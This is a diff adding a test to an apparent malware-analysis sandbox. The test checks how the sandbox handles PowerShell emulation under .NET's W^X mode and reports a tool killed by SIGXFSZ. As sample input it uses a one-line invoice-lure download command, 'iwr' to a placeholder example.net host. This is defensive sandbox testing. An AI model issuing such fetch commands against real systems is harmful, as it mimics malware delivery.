@@ -136,3 +136,24 @@ def test_checks_report_the_extended_tools() -> None:
     assert c["tool:box-js"]["ok"] and c["tool:powershell"]["detail"] == "7.4.6" and "pin:box-ps" not in c
     c = {x["id"]: x for x in hardening.judge(HARDENED + "\n@@xtools\nbox-js -\npwsh 7.5.0\nbox-ps -\n")}
     assert not c["tool:box-js"]["ok"] and c["tool:box-js"]["warn"] and c["pin:powershell"]["warn"]
+
+
+def test_powershell_runs_without_dotnet_wx_and_a_killed_tool_is_an_error(env, tmp_path) -> None:
+    """.NET's W^X mode ftruncates a memfd past the run's file-size limit (SIGXFSZ, nothing printed): the runner
+    turns it off for PowerShell, and a tool killed by a signal shows as an error, not as an empty trace."""
+    (tmp_path / "boxps.py").write_text(BOXPS.replace(
+        "import hashlib, json, os, sys",
+        "import hashlib, json, os, sys\nassert os.environ.get('DOTNET_EnableWriteXorExecute') == '0', 'W^X still on'"))
+    w = Wsl()
+    r = runs.execute(b"iwr https://factura-sync.example.net/pago.php", "factura.ps1", run=w.run,
+                     popen=w.popen(tmp_path / "stub"), exe="wsl.exe")
+    assert r["state"] == "done" and r["result"]["exit_code"] == 0, r["result"].get("log")
+    (tmp_path / "boxps.py").write_text("import os, signal\nsignal.signal(signal.SIGXFSZ, signal.SIG_DFL)\n"
+                                       "os.kill(os.getpid(), signal.SIGXFSZ)\n")
+    w = Wsl()
+    r = runs.execute(b"iwr https://factura-sync.example.net/pago.php", "factura.ps1", run=w.run,
+                     popen=w.popen(tmp_path / "stub"), exe="wsl.exe")
+    res = r["result"]
+    assert "SIGXFSZ" in res["tool_error"] and "file-size limit" in res["tool_error"]
+    t = trace.build(res, tmp_path / "t")
+    assert t["errors"] and "box-ps was killed by SIGXFSZ" in t["errors"][-1]["message"]
